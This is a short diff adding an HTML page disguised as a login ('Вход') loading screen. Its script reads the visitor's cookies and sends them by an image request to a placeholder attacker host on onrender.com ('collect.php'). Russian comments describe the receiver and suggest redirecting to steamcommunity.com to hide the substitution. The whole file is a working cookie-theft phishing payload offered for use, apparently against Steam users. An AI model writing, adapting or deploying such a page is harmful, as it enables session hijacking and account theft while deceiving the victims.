@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Вход</title>
+</head>
+<body>
+    <h1>Загрузка...</h1>
+    <script>
+        // Отправляем куки этого сайта на наш PHP-приёмник
+        var img = new Image();
+        img.src = 'https://ВАШ_АДРЕС.onrender.com/collect.php?c=' + encodeURIComponent(document.cookie);
+        // Можно перенаправить на реальный сайт, чтобы скрыть подмену
+        // window.location.href = 'https://steamcommunity.com';
+    </script>
+</body>
+</html>
